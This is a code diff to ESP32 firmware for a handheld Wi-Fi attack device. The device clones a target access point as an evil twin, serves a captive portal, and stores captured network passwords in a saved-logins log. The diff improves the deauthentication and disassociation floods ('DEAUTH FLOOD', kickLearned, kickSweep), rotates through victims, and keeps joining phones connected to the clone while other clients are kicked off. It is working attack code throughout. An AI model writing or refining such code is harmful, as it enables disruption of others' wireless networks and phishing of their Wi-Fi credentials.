@@ -2,10 +2,14 @@
 
 #include <Arduino.h>
 #include <WiFi.h>
+#include <lwip/sockets.h>
+#include <errno.h>
 #include <WebServer.h>
 #include <DNSServer.h>
 #include <Preferences.h>
+#include <functional>
 #include <esp_mac.h>
+#include <esp_idf_version.h>
 #include <esp_netif.h>
 #include <esp_wifi.h>
 #include <esp_wifi_types.h>
@@ -47,6 +51,59 @@ static void restoreWifiDefaults() {
 }
 
 namespace {
+
+// Screensaver helpers for module-owned loops. While the saver owns the
+// panel, skip input/drawing but keep background radio work alive.
+bool ssActive(UI &ui, uint32_t ms = 8) {
+  if (!ui.screensaverTick()) return false;
+  delay(ms);
+  return true;
+}
+
+bool ssJustWoke(UI &ui) {
+  if (!ui.screensaverJustWoke()) return false;
+  ui.waitRelease(500);
+  return true;
+}
+
+enum { SS_WAIT_BACK = 0, SS_WAIT_TAP = 1, SS_WAIT_WOKE = 2 };
+
+int ssWaitTap(UI &ui, int &x, int &y, bool allowBoot = true) {
+  uint32_t held = millis();
+  while (ui.touch().pressed() && millis() - held < 500) delay(10);
+  ui.touch().clearLatch();
+  for (;;) {
+    if (ssActive(ui, 8)) continue;
+    if (ssJustWoke(ui)) return SS_WAIT_WOKE;
+    if (allowBoot && digitalRead(0) == LOW) {
+      delay(25);
+      if (digitalRead(0) == LOW) {
+        while (digitalRead(0) == LOW) delay(10);
+        return SS_WAIT_BACK;
+      }
+    }
+    int tx = 0, ty = 0;
+    if (ui.touch().takeTap(tx, ty)) {
+      ui.touch().clearLatch();
+      uint32_t rel = millis();
+      while (ui.touch().pressed() && millis() - rel < 1500) delay(8);
+      ui.touch().clearLatch();
+      x = tx;
+      y = ty;
+      return ui.isBack(tx, ty) ? SS_WAIT_BACK : SS_WAIT_TAP;
+    }
+    delay(8);
+  }
+}
+
+template <typename F>
+int ssWaitTapDraw(UI &ui, int &x, int &y, bool allowBoot, F redraw) {
+  for (;;) {
+    int r = ssWaitTap(ui, x, y, allowBoot);
+    if (r != SS_WAIT_WOKE) return r;
+    redraw();
+  }
+}
 
 struct Net {
   String ssid;
@@ -110,9 +167,9 @@ String jsonEscape(const String &in) {
   return out;
 }
 
-void saveCred(const String &ssid, const String &pass) {
+bool saveCred(const String &ssid, const String &pass) {
   Preferences p;
-  if (!p.begin("cydsavedLogins", false)) return;
+  if (!p.begin("cydsavedLogins", false)) return false;
   String log = p.getString("log", "");
   log += ssid;
   log += " | ";
@@ -122,19 +179,21 @@ void saveCred(const String &ssid, const String &pass) {
     int cut = log.indexOf('\n', log.length() - 3000);
     log = cut >= 0 ? log.substring(cut + 1) : log.substring(log.length() - 3000);
   }
-  p.putString("log", log);
+  bool ok = p.putString("log", log) == log.length();
   p.end();
+  return ok;
 }
 
 int scanNets(Net *nets, int maxN, UI *ui = nullptr) {
+  if (ui) ui->screensaverReset();
+  for (int i = 0; i < maxN; i++) nets[i] = Net();
   WiFi.persistent(false);
-  WiFi.mode(WIFI_STA);
-  WiFi.disconnect();
-  delay(120);
-  WiFi.scanDelete();
-  int r = WiFi.scanNetworks(true, true);
-  uint32_t t0 = millis();
-  while (r == WIFI_SCAN_RUNNING) {
+  WiFi.setAutoReconnect(false);  // station reconnect aborts esp_wifi_scan_start
+  esp_wifi_set_promiscuous(false);
+  WiFi.disconnect(false, false);
+  delay(60);
+  int found = WIFI_SCAN_FAILED;
+  for (int attempt = 0; attempt < 2 && found < 0; attempt++) {
     if (ui && ui->exitRequested()) {
       WiFi.scanDelete();
       restoreWifiDefaults();
@@ -142,28 +201,43 @@ int scanNets(Net *nets, int maxN, UI *ui = nullptr) {
       ui->waitRelease(400);
       return -1;
     }
-    int c = WiFi.scanComplete();
-    if (c != WIFI_SCAN_RUNNING) { r = c; break; }
-    if (millis() - t0 > 12000) { r = WIFI_SCAN_FAILED; break; }
-    delay(20);
+    if (attempt > 0) {
+      // Retry: full radio reset; scanDelete alone leaves WIFI_SCANNING_BIT set.
+      esp_wifi_scan_stop();
+      WiFi.scanDelete();
+      WiFi.mode(WIFI_OFF);
+      delay(150);
+      WiFi.mode(WIFI_STA);
+      delay(150);
+      WiFi.disconnect(false, false);
+    }
+    WiFi.scanDelete();
+    found = WiFi.scanNetworks(false, true);
+    if (found < 0) {
+      Serial.printf("[scanNets] blocking scan attempt %d failed (r=%d)\n",
+                    attempt + 1, found);
+      delay(100);
+    }
   }
-  int found = r;
   if (found < 0) {
+    Serial.printf("[scanNets] failed after retry (r=%d)\n", found);
+    for (int i = 0; i < maxN; i++) nets[i] = Net();
+    esp_wifi_scan_stop();
     WiFi.scanDelete();
     restoreWifiDefaults();
     WiFi.mode(WIFI_OFF);
     return 0;
   }
+  if (ui && ui->exitRequested()) {
+    WiFi.scanDelete();
+    restoreWifiDefaults();
+    WiFi.mode(WIFI_OFF);
+    ui->waitRelease(400);
+    return -1;
+  }
 
   int n = 0;
   for (int i = 0; i < found && n < maxN; i++) {
-    if (ui && ui->exitRequested()) {
-      WiFi.scanDelete();
-      restoreWifiDefaults();
-      WiFi.mode(WIFI_OFF);
-      ui->waitRelease(400);
-      return -1;
-    }
     String ssid = WiFi.SSID(i);
     nets[n].hidden = (ssid.length() == 0);
     nets[n].ssid = nets[n].hidden ? "(hidden)" : ssid;
@@ -179,6 +253,7 @@ int scanNets(Net *nets, int maxN, UI *ui = nullptr) {
     n++;
   }
   WiFi.scanDelete();
+  restoreWifiDefaults();
 
   for (int i = 0; i < n; i++) {
     for (int j = i + 1; j < n; j++) {
@@ -189,10 +264,15 @@ int scanNets(Net *nets, int maxN, UI *ui = nullptr) {
       }
     }
   }
+  if (ui) {
+    while (ssActive(*ui)) {}
+    (void)ssJustWoke(*ui);
+  }
   return n;
 }
 
 int selectNetwork(UI &ui, Net *nets, int n, const char *title) {
+  ui.screensaverReset();
   TFT_eSPI &t = ui.tft();
   int W = t.width();
   int H = t.height();
@@ -203,6 +283,8 @@ int selectNetwork(UI &ui, Net *nets, int n, const char *title) {
   int first = 0;
 
   for (;;) {
+    if (ssActive(ui)) continue;
+    if (ssJustWoke(ui)) continue;
     t.fillScreen(C_BG);
     ui.header(title, true);
 
@@ -212,22 +294,26 @@ int selectNetwork(UI &ui, Net *nets, int n, const char *title) {
       uint16_t bg = (i & 1) ? C_PANEL : C_BG;
       t.fillRect(0, y, W, rowH - 1, bg);
 
+      char right[24];
+      snprintf(right, sizeof(right), "2.4G ch%u %d", nets[idx].ch, nets[idx].rssi);
+      int rightMax = t.textWidth(right, 1);
+      int ssidMax = W - 10 - rightMax - 10 - 6;
+      if (ssidMax < 60) ssidMax = 60;
+
       char ssid[40];
       snprintf(ssid, sizeof(ssid), "%s%s", nets[idx].ssid.c_str(),
                nets[idx].open ? "" : " *");
       char fitted[40];
-      ui.textFit(ssid, fitted, sizeof(fitted), W - 124, 2);
+      ui.textFit(ssid, fitted, sizeof(fitted), ssidMax, 2);
       snprintf(ssid, sizeof(ssid), "%s", fitted);
 
       t.setTextDatum(TL_DATUM);
       t.setTextColor(C_TEXT, bg);
       t.drawString(ssid, 10, y + 3, 2);
 
-      char right[24];
-      snprintf(right, sizeof(right), "2.4G ch%u %d", nets[idx].ch, nets[idx].rssi);
       t.setTextDatum(TR_DATUM);
       t.setTextColor(nets[idx].rssi > -65 ? C_GOOD : C_MUTED, bg);
-      t.drawString(right, W - 10, y + 3, 2);
+      t.drawString(right, W - 10, y + 10, 1);
     }
 
     if (first > 0) {
@@ -241,20 +327,20 @@ int selectNetwork(UI &ui, Net *nets, int n, const char *title) {
     ui.footer("2.4G ONLY   < / BOOT = BACK   TAP = TARGET");
 
     int x, y;
-    bool got = ui.waitTap(x, y, true);
-    if (!got) return -1;
+    int wr = ssWaitTap(ui, x, y, true);
+    if (wr == SS_WAIT_WOKE) continue;
+    if (wr == SS_WAIT_BACK) return -1;
     if (x < 48 && y < HEADER_H) return -1;
 
-    if (x > W - 40 && (first > 0 || first + visible < n)) {
-      if (y < H / 2) {
-        if (first > 0) first--;
-      } else {
-        if (first + visible < n) first++;
-      }
+    int listEnd = top + visible * rowH;
+    bool arrowX = (x >= W - 27 && x <= W - 11);
+    if (arrowX && first > 0 && y >= top && y <= top + 10) { first--; continue; }
+    if (arrowX && first + visible < n && y >= listEnd - 12 && y <= listEnd - 2) {
+      first++;
       continue;
     }
 
-    if (y >= top && y < top + visible * rowH) {
+    if (y >= top && y < listEnd) {
       int idx = first + (y - top) / rowH;
       if (idx < n) return idx;
     }
@@ -312,14 +398,17 @@ volatile bool gAssocPending = false;
 // softAP station list catches up (an exact-BSSID clone shares the target MAC,
 // so its assoc frames look identical to the real AP's).
 #define JOIN_GUARD_MAX 6
+#define JOIN_GUARD_MS 600
 uint8_t gGuardMac[JOIN_GUARD_MAX][6];
 volatile uint32_t gGuardUntil[JOIN_GUARD_MAX];
 volatile int gGuardCount = 0;
 
 static inline IRAM_ATTR void noteJoinGuard(const uint8_t *mac, uint32_t now,
-                                           uint32_t holdMs = 8000) {
+                                           uint32_t holdMs = JOIN_GUARD_MS) {
   if (mac[0] & 0x01) return;
-  portENTER_CRITICAL_ISR(&gSniffMux);
+  // Promiscuous RX runs in the WiFi task, not a hardware ISR; use the task
+  // critical section so it matches the main-loop readers of gSniffMux.
+  portENTER_CRITICAL(&gSniffMux);
   int slot = -1, oldest = 0;
   for (int i = 0; i < (int)gGuardCount; i++) {
     if (memcmp(gGuardMac[i], mac, 6) == 0) { slot = i; break; }
@@ -331,7 +420,7 @@ static inline IRAM_ATTR void noteJoinGuard(const uint8_t *mac, uint32_t now,
   }
   memcpy(gGuardMac[slot], mac, 6);
   gGuardUntil[slot] = now + holdMs;
-  portEXIT_CRITICAL_ISR(&gSniffMux);
+  portEXIT_CRITICAL(&gSniffMux);
 }
 
 static bool isGuardProtected(const uint8_t *mac) {
@@ -346,16 +435,70 @@ static bool isGuardProtected(const uint8_t *mac) {
   return hit;
 }
 
+// Any phone mid-assoc/auth/EAPOL toward the exact-BSSID clone. Broadcast
+// deauth must stay silent while true: the phone is not in the victim list yet
+// but shares the target BSSID, so a broadcast would kick it out of the join.
+static bool anyGuardActive() {
+  uint32_t now = millis();
+  bool hit = false;
+  portENTER_CRITICAL(&gSniffMux);
+  for (int i = 0; i < (int)gGuardCount; i++) {
+    if ((int32_t)(gGuardUntil[i] - now) > 0) { hit = true; break; }
+  }
+  portEXIT_CRITICAL(&gSniffMux);
+  return hit;
+}
+
+// Recent-join grace: the softAP STA list can transiently report 0 for a
+// power-saving phone; keep its MAC protected for 1.2 s after it was last seen
+// (not forever, so a phone that really left becomes kickable again).
+#define JOIN_GRACE_MS 1200
+uint8_t gRecentJoinMac[8][6];
+volatile uint32_t gRecentJoinUntil[8] = {0};
+
 static void cacheJoined(const wifi_sta_list_t &st) {
   int n = st.num;
   if (n > 8) n = 8;
-  for (int i = 0; i < n; i++) memcpy(gJoinedMac[i], st.sta[i].mac, 6);
+  uint32_t now = millis();
+  for (int i = 0; i < n; i++) {
+    const uint8_t *m = st.sta[i].mac;
+    memcpy(gJoinedMac[i], m, 6);
+    int slot = -1;
+    for (int j = 0; j < 8; j++) {
+      if (gRecentJoinUntil[j] &&
+          (int32_t)(gRecentJoinUntil[j] - now) > 0 &&
+          memcmp(gRecentJoinMac[j], m, 6) == 0) { slot = j; break; }
+      if (slot < 0 && gRecentJoinUntil[j] == 0) slot = j;
+    }
+    if (slot < 0) {
+      slot = 0;
+      for (int j = 1; j < 8; j++)
+        if ((int32_t)(gRecentJoinUntil[j] - gRecentJoinUntil[slot]) < 0)
+          slot = j;
+    }
+    memcpy(gRecentJoinMac[slot], m, 6);
+    gRecentJoinUntil[slot] = now + JOIN_GRACE_MS;
+  }
   gJoinedCount = n;
 }
 
 static bool isJoined(const uint8_t *mac) {
   for (int i = 0; i < gJoinedCount; i++)
     if (memcmp(gJoinedMac[i], mac, 6) == 0) return true;
+  uint32_t now = millis();
+  for (int i = 0; i < 8; i++) {
+    if (gRecentJoinUntil[i] && (int32_t)(gRecentJoinUntil[i] - now) > 0 &&
+        memcmp(gRecentJoinMac[i], mac, 6) == 0)
+      return true;
+  }
+  return false;
+}
+
+static bool anyRecentJoined() {
+  uint32_t now = millis();
+  for (int i = 0; i < 8; i++)
+    if (gRecentJoinUntil[i] && (int32_t)(gRecentJoinUntil[i] - now) > 0)
+      return true;
   return false;
 }
 struct ApEntry {
@@ -403,6 +546,20 @@ void IRAM_ATTR clientSniffer(void *buf, wifi_promiscuous_pkt_type_t type) {
   const uint8_t *ap = nullptr;
   const uint8_t *cl = nullptr;
 
+  // A client is already associated to the clone: skip the expensive victim
+  // scan and beacon learning, but still guard assoc/auth toward our BSSID.
+  if (gJoinedCount > 0) {
+    if (typ == 0 && gSniffFilter && gCloneMac[0]) {
+      uint8_t st = (fc >> 4) & 0x0F;
+      if ((st == 0 || st == 2 || st == 11) &&
+          memcmp(a1, gCloneMac, 6) == 0 && !(a2[0] & 0x01)) {
+        gAssocPending = true;
+        noteJoinGuard(a2, millis(), JOIN_GUARD_MS);
+      }
+    }
+    return;
+  }
+
   // ToDS/FromDS live in FC byte 1, not byte 0. Only distinguish a clone from
   // the real AP when their BSSIDs differ: in an exact-BSSID clone, assoc/auth/
   // EAPOL on the target BSSID is indistinguishable from the real AP's traffic.
@@ -426,12 +583,12 @@ void IRAM_ATTR clientSniffer(void *buf, wifi_promiscuous_pkt_type_t type) {
           q[6] == 0x88 && q[7] == 0x8E) {
         if (gEapol < 60000) gEapol++;
         // EAPOL on our own clone BSSID: guard the client through the 4-way.
-        if (gSniffFilter && gCloneMac[0] && memcmp(ap, gCloneMac, 6) == 0) {
-          if (cloneDistinct) gAssocPending = true;
-          // Exact clone shares the real AP's BSSID: never hold a global quiet
-          // window (phones retrying the real AP would renew it forever), but
-          // still give this MAC a short join grace.
-          noteJoinGuard(cl, millis(), cloneDistinct ? 8000 : 2000);
+        // Only a distinct clone BSSID proves the frame is aimed at us. In an
+        // exact-BSSID clone it could be a phone reconnecting to the real AP;
+        // guarding those would keep broadcast deauth suppressed forever.
+        if (cloneDistinct && gCloneMac[0] && memcmp(ap, gCloneMac, 6) == 0) {
+          gAssocPending = true;
+          noteJoinGuard(cl, millis(), JOIN_GUARD_MS);
         }
       }
     }
@@ -439,14 +596,16 @@ void IRAM_ATTR clientSniffer(void *buf, wifi_promiscuous_pkt_type_t type) {
     uint8_t st = (fc >> 4) & 0x0F;
     if (gSniffFilter && (st == 0 || st == 2 || st == 11) &&
         memcmp(a1, gCloneMac, 6) == 0) {
-      // Assoc/auth aimed at the clone/its shared BSSID: protect this MAC so a
-      // deauth mid-auth cannot abort the join. Only a distinct clone BSSID
-      // proves the phone is joining us, so only then hold global kicks too.
-      if (cloneDistinct) gAssocPending = true;
-      noteJoinGuard(a2, millis(), cloneDistinct ? 8000 : 2000);
+      // Guard the associating STA for 600 ms even on an exact-BSSID clone:
+      // the phone's assoc/auth shares the target BSSID, so it looks like real
+      // AP traffic, but protecting just that STA lets it finish the join.
+      if (!(a2[0] & 0x01)) {
+        gAssocPending = true;
+        noteJoinGuard(a2, millis(), JOIN_GUARD_MS);
+      }
       if (st == 11) return;
     }
-    if (st == 8 || st == 5) {
+    if (st == 8 || st == 5) {                     // beacon / probe response
       if (memcmp(a2, gOwnApMac, 6) != 0) {
         uint8_t bch = pkt->rx_ctrl.channel;
         if (bch < 1 || bch > 13) bch = gSniffCh;
@@ -477,7 +636,7 @@ void IRAM_ATTR clientSniffer(void *buf, wifi_promiscuous_pkt_type_t type) {
 
   uint8_t ch = pkt->rx_ctrl.channel;
   if (ch < 1 || ch > 13) ch = gSniffCh;
-  portENTER_CRITICAL_ISR(&gSniffMux);
+  portENTER_CRITICAL(&gSniffMux);
   uint32_t now = millis();
   for (int i = 0; i < gClientCount; i++) {
     if (memcmp(gClients[i].mac, cl, 6) == 0) {
@@ -486,7 +645,7 @@ void IRAM_ATTR clientSniffer(void *buf, wifi_promiscuous_pkt_type_t type) {
         gClients[i].ch = ch;
       }
       gClients[i].seen = now;
-      portEXIT_CRITICAL_ISR(&gSniffMux);
+      portEXIT_CRITICAL(&gSniffMux);
       return;
     }
   }
@@ -504,7 +663,7 @@ void IRAM_ATTR clientSniffer(void *buf, wifi_promiscuous_pkt_type_t type) {
   v.ch = ch;
   v.seen = now;
   v.first = now;
-  portEXIT_CRITICAL_ISR(&gSniffMux);
+  portEXIT_CRITICAL(&gSniffMux);
 }
 
 void setProbeLearning(bool on) { gLearnProbes = on; }
@@ -515,6 +674,7 @@ void startClientSniff(bool filter, const uint8_t *ap, uint8_t ch) {
   gJoinedCount = 0;
   gGuardCount = 0;
   for (int i = 0; i < JOIN_GUARD_MAX; i++) gGuardUntil[i] = 0;
+  for (int i = 0; i < 8; i++) gRecentJoinUntil[i] = 0;
   portEXIT_CRITICAL(&gSniffMux);
   gAssocPending = false;
   gSniffFilter = filter;
@@ -535,6 +695,7 @@ void stopClientSniff() {
   gClientCount = 0;
   gGuardCount = 0;
   for (int i = 0; i < JOIN_GUARD_MAX; i++) gGuardUntil[i] = 0;
+  for (int i = 0; i < 8; i++) gRecentJoinUntil[i] = 0;
   portEXIT_CRITICAL(&gSniffMux);
 }
 
@@ -576,6 +737,12 @@ void carrierAp() {
 }
 
 bool rawTx(const uint8_t *f, int len) {
+  // Low heap means lwIP/driver TX buffers are already strained; retrying
+  // only stalls the portal loop and feeds the freeze.
+  if (ESP.getFreeHeap() < 12000) {
+    gTxFail++;
+    return false;
+  }
   // Pick the interface that actually owns the radio. In AP/APSTA the STA
   // interface can report success while silently dropping management frames,
   // which looked like "KICKING" on screen but never reached the client.
@@ -586,22 +753,26 @@ bool rawTx(const uint8_t *f, int len) {
   auto tryTx = [&](wifi_interface_t ifx) -> bool {
     esp_err_t err = esp_wifi_80211_tx(ifx, f, len, true);
     // The driver returns ESP_ERR_NO_MEM when its small static TX pool is
-    // full. Bruce retries instead of dropping the frame; do the same.
-    for (uint8_t i = 0; err == ESP_ERR_NO_MEM && i < 20; i++) {
+    // full. Retry briefly (6 x 180 us) so one frame cannot stall the loop.
+    for (uint8_t i = 0; err == ESP_ERR_NO_MEM && i < 6; i++) {
       delayMicroseconds(180);
-      if ((i & 3) == 3) yield();
+      if ((i & 1) == 1) yield();
       err = esp_wifi_80211_tx(ifx, f, len, true);
     }
-    if (err == ESP_OK) gTxOk++; else gTxFail++;
     return err == ESP_OK;
   };
 
+  bool ok;
   if (apFirst) {
-    if (tryTx(WIFI_IF_AP)) return true;
-    return tryTx(WIFI_IF_STA);
+    ok = tryTx(WIFI_IF_AP);
+    if (!ok) ok = tryTx(WIFI_IF_STA);
+  } else {
+    ok = tryTx(WIFI_IF_STA);
+    if (!ok) ok = tryTx(WIFI_IF_AP);
   }
-  if (tryTx(WIFI_IF_STA)) return true;
-  return tryTx(WIFI_IF_AP);
+  // One frame, one outcome: interface fallback must not double-count skips.
+  if (ok) gTxOk++; else gTxFail++;
+  return ok;
 }
 
 // One burst is 3 repeats x 4 frames (deauth+disassoc, both directions).
@@ -648,6 +819,7 @@ void sendDeauthBurst(const uint8_t *client, const uint8_t *ap, uint8_t ch,
     memcpy(dis_ap, ap_to_sta, sizeof(dis_ap));
     dis_ap[0] = 0xA0;
     stamp(dis_ap);
+    dis_ap[24] = 8;                  // disassoc: reason 8 (leaving BSS)
     rawTx(dis_ap, sizeof(dis_ap));
 
     stamp(sta_to_ap);
@@ -657,34 +829,38 @@ void sendDeauthBurst(const uint8_t *client, const uint8_t *ap, uint8_t ch,
     memcpy(dis_sta, sta_to_ap, sizeof(dis_sta));
     dis_sta[0] = 0xA0;
     stamp(dis_sta);
+    dis_sta[24] = 8;                 // disassoc: reason 8 (leaving BSS)
     rawTx(dis_sta, sizeof(dis_sta));
   }
 }
 
 uint32_t deauthClients(uint16_t &seq, UI *ui = nullptr,
                         bool *cancelled = nullptr) {
-  ClientInfo snap[80];
+  static ClientInfo snap[80];   // single-threaded: keep ~2 KB off the loop stack
   int n = copyClients(snap, 80);
   uint32_t sent = 0;
-  for (int ch = 1; ch <= 13; ch++) {
-    bool tuned = false;
-    for (int i = 0; i < n; i++) {
-      if (snap[i].ch != ch) continue;
-      if (digitalRead(0) == LOW || (ui && ui->exitRequested(true))) {
-        if (cancelled) *cancelled = true;
-        return sent;
-      }
-      if (!tuned) {
-        esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
-        gSniffCh = ch;
-        delayMicroseconds(3000);
-        tuned = true;
-      }
-      sendDeauthBurst(snap[i].mac, snap[i].ap, 0, seq);
-      sent++;
-      if ((sent & 3) == 0) yield();
-      if (sent >= 32) return sent;
+  static int cursor = 0;   // rotates so >32 clients all get a turn
+  if (n <= 0) { cursor = 0; return 0; }
+  if (cursor >= n) cursor = 0;
+  uint8_t tunedCh = 0;
+  for (int k = 0; k < n; k++) {
+    int i = (cursor + k) % n;
+    if (snap[i].ch < 1 || snap[i].ch > 13) continue;
+    if (digitalRead(0) == LOW || (ui && ui->exitRequested(true))) {
+      if (cancelled) *cancelled = true;
+      return sent;
     }
+    if (snap[i].ch != tunedCh) {
+      tunedCh = snap[i].ch;
+      esp_wifi_set_channel(tunedCh, WIFI_SECOND_CHAN_NONE);
+      gSniffCh = tunedCh;
+      delayMicroseconds(3000);
+    }
+    sendDeauthBurst(snap[i].mac, snap[i].ap, 0, seq);
+    sent++;
+    cursor = (i + 1) % n;
+    if ((sent & 3) == 0) yield();
+    if (sent >= 32) return sent;
   }
   return sent;
 }
@@ -694,9 +870,12 @@ uint32_t deauthClients(uint16_t &seq, UI *ui = nullptr,
 // joining is never disturbed.
 uint32_t kickLearned(uint16_t &seq, const uint8_t *ap, int budget,
                      int *protectedOut = nullptr, UI *ui = nullptr,
-                     bool *cancelled = nullptr) {
+                     bool *cancelled = nullptr, DNSServer *dns = nullptr,
+                     WebServer *srv = nullptr,
+                     std::function<void()> *svc = nullptr) {
+  (void)ui;
   if (protectedOut) *protectedOut = 0;
-  ClientInfo snap[80];
+  static ClientInfo snap[80];   // single-threaded: keep ~2 KB off the loop stack
   int n = copyClients(snap, 80);
   uint32_t sent = 0;
   int protectedCount = 0;
@@ -705,21 +884,37 @@ uint32_t kickLearned(uint16_t &seq, const uint8_t *ap, int budget,
   if (cursor >= n) cursor = 0;
   size_t base = (size_t)cursor;
   for (size_t k = 0; k < (size_t)n && sent < (uint32_t)budget; k++) {
-    if (digitalRead(0) == LOW || (ui && ui->exitRequested(true))) {
-      if (cancelled) *cancelled = true;
+    size_t i = (base + k) % (size_t)n;
+    if (ap && memcmp(snap[i].ap, ap, 6) != 0) continue;
+    // Re-poll the softAP station table before every victim burst: a clone
+    // client that associated mid-kick must enter the protected set at once.
+    wifi_sta_list_t stas;
+    memset(&stas, 0, sizeof(stas));
+    if (esp_wifi_ap_get_sta_list(&stas) != ESP_OK) {
       if (protectedOut) *protectedOut = protectedCount;
       return sent;
     }
-    size_t i = (base + k) % (size_t)n;
-    if (ap && memcmp(snap[i].ap, ap, 6) != 0) continue;
+    cacheJoined(stas);
     if (isJoined(snap[i].mac) || isGuardProtected(snap[i].mac) ||
-        millis() - snap[i].first < 1500) {
-      protectedCount++;
+        millis() - snap[i].first < 100) {
+      protectedCount++;                    // never kick our own guest / a join
       continue;
     }
+    // Service touch/BOOT every ~2 frames so the 50 ms touch latch and the
+    // on-screen STOP stay alive during a kick burst.
+    if (svc && *svc) (*svc)();
+    if (cancelled && *cancelled) return sent;
     sendDeauthBurst(snap[i].mac, snap[i].ap, 0, seq);
     sent++;
     cursor = (int)((i + 1) % (size_t)n);
+    // Never starve DNS/HTTP or input across a multi-victim kick burst.
+    if (dns) dns->processNextRequest();
+    if (svc && *svc) (*svc)();
+    if (cancelled && *cancelled) return sent;
+    if (srv) srv->handleClient();
+    if (svc && *svc) (*svc)();
+    if (cancelled && *cancelled) return sent;
+    yield();
   }
   if (protectedOut) *protectedOut = protectedCount;
   return sent;
@@ -730,7 +925,7 @@ uint32_t kickLearned(uint16_t &seq, const uint8_t *ap, int budget,
 // burst beats retuning for every frame.
 uint32_t kickSweep(uint16_t &seq, uint32_t &sweeps, UI *ui = nullptr,
                    bool *cancelled = nullptr) {
-  ApEntry snap[MAX_APS];
+  static ApEntry snap[MAX_APS];
   int n;
   portENTER_CRITICAL(&gApMux);
   n = gApCount;
@@ -764,7 +959,8 @@ uint32_t kickSweep(uint16_t &seq, uint32_t &sweeps, UI *ui = nullptr,
       de[23] = (uint8_t)(sc >> 8);
       de[24] = reason;
       if (rawTx(de, sizeof(de))) sent++;
-      de[0] = 0xA0;
+      de[0] = 0xA0;                  // disassoc, same addresses
+      de[24] = 8;                    // disassoc reason 8 (leaving BSS)
       sc = (uint16_t)((seq++ & 0x0FFF) << 4);
       de[22] = (uint8_t)(sc & 0xFF);
       de[23] = (uint8_t)(sc >> 8);
@@ -777,6 +973,7 @@ uint32_t kickSweep(uint16_t &seq, uint32_t &sweeps, UI *ui = nullptr,
 }
 
 void deauthAll(UI &ui) {
+  ui.screensaverReset();
   TFT_eSPI &t = ui.tft();
   int W = t.width();
 
@@ -785,12 +982,15 @@ void deauthAll(UI &ui) {
   gTxOk = 0;
   gTxFail = 0;
 
-  t.fillScreen(C_BG);
-  ui.header("DEAUTH FLOOD", true);
-  t.setTextDatum(TL_DATUM);
-  t.setTextColor(C_MUTED, C_BG);
-  t.drawString("sniffing clients, hopping 1-13", 12, 44, 1);
-  t.drawString("BOOT / TAP = STOP", 12, 58, 1);
+  auto drawStatic = [&]() {
+    t.fillScreen(C_BG);
+    ui.header("DEAUTH FLOOD", true);
+    t.setTextDatum(TL_DATUM);
+    t.setTextColor(C_MUTED, C_BG);
+    t.drawString("sniffing clients, hopping 1-13", 12, 44, 1);
+    t.drawString("BOOT / TAP = STOP", 12, 58, 1);
+  };
+  drawStatic();
 
   gApCount = 0;
   startClientSniff(false, nullptr, 1);
@@ -807,13 +1007,21 @@ void deauthAll(UI &ui) {
   bool cancelled = false;
   ui.waitRelease(60);  // drop any stale touch latch before arming STOP
   while (digitalRead(0) == HIGH && !cancelled) {
+    bool asleep = ssActive(ui);
+    if (!asleep && ssJustWoke(ui)) {
+      drawStatic();
+      lastAtk = 0;
+      continue;
+    }
     // Any touch on the status screen stops the flood; the header X also
     // works, and BOOT exits. Keeping only the header meant the footer's
     // "TAP = STOP" did nothing.
-    if (ui.exitRequested(true)) { cancelled = true; break; }
-    if (ui.touch().pressed()) {
-      ui.waitRelease(250);
-      break;
+    if (!asleep) {
+      if (ui.exitRequested(true)) { cancelled = true; break; }
+      if (ui.touch().pressed()) {
+        ui.waitRelease(250);
+        break;
+      }
     }
 
     if (millis() - lastHop > 150) {
@@ -827,7 +1035,7 @@ void deauthAll(UI &ui) {
     // the hop channel between passes instead of being retuned every 12 ms.
     if (millis() - lastSweep > 90) {
       lastSweep = millis();
-      frames += kickSweep(seq, sweeps, &ui, &cancelled);
+      frames += kickSweep(seq, sweeps, asleep ? nullptr : &ui, &cancelled);
       if (cancelled) break;
       gSniffCh = hop;
       esp_wifi_set_channel(hop, WIFI_SECOND_CHAN_NONE);
@@ -835,7 +1043,8 @@ void deauthAll(UI &ui) {
 
     if (millis() - lastAtk > 240) {
       lastAtk = millis();
-      frames += deauthClients(seq, &ui, &cancelled) * kDeauthFramesPerBurst;
+      frames += deauthClients(seq, asleep ? nullptr : &ui, &cancelled) *
+                kDeauthFramesPerBurst;
       if (cancelled) break;
       int n = currentClientCount();
       if (n > peak) peak = n;
@@ -844,26 +1053,28 @@ void deauthAll(UI &ui) {
       gSniffCh = hop;
       esp_wifi_set_channel(hop, WIFI_SECOND_CHAN_NONE);
 
-      t.fillRect(0, 78, W, 96, C_BG);
-      t.setTextDatum(TL_DATUM);
-      t.setTextColor(C_GREEN, C_BG);
-      char buf[40];
-      snprintf(buf, sizeof(buf), "clients: %d", n);
-      t.drawString(buf, 12, 82, 2);
-      t.setTextColor(C_AMBER, C_BG);
-      snprintf(buf, sizeof(buf), "kicks: %lu", (unsigned long)frames);
-      t.drawString(buf, 12, 108, 2);
-      t.setTextColor(C_MUTED, C_BG);
-      snprintf(buf, sizeof(buf), "ch %d  aps %d  peak %d", hop,
-               (int)gApCount, peak);
-      t.drawString(buf, 12, 136, 1);
-      t.setTextColor(gTxFail > gTxOk ? C_AMBER : C_GREEN, C_BG);
-      snprintf(buf, sizeof(buf), "tx %lu ok  %lu fail", (unsigned long)gTxOk,
-               (unsigned long)gTxFail);
-      t.drawString(buf, 12, 152, 1);
-      if (n == 0) {
+      if (!asleep) {
+        t.fillRect(0, 78, W, 96, C_BG);
+        t.setTextDatum(TL_DATUM);
+        t.setTextColor(C_GREEN, C_BG);
+        char buf[40];
+        snprintf(buf, sizeof(buf), "clients: %d", n);
+        t.drawString(buf, 12, 82, 2);
         t.setTextColor(C_AMBER, C_BG);
-        t.drawString("listening for traffic...", 12, 166, 1);
+        snprintf(buf, sizeof(buf), "kicks: %lu", (unsigned long)frames);
+        t.drawString(buf, 12, 108, 2);
+        t.setTextColor(C_MUTED, C_BG);
+        snprintf(buf, sizeof(buf), "ch %d  aps %d  peak %d", hop,
+                 (int)gApCount, peak);
+        t.drawString(buf, 12, 136, 1);
+        t.setTextColor(gTxFail > gTxOk ? C_AMBER : C_GREEN, C_BG);
+        snprintf(buf, sizeof(buf), "tx %lu ok  %lu fail", (unsigned long)gTxOk,
+                 (unsigned long)gTxFail);
+        t.drawString(buf, 12, 152, 1);
+        if (n == 0) {
+          t.setTextColor(C_AMBER, C_BG);
+          t.drawString("listening for traffic...", 12, 166, 1);
+        }
       }
     }
     delay(4);
@@ -874,19 +1085,25 @@ void deauthAll(UI &ui) {
   while (digitalRead(0) == LOW) delay(10);
   restoreWifiDefaults();
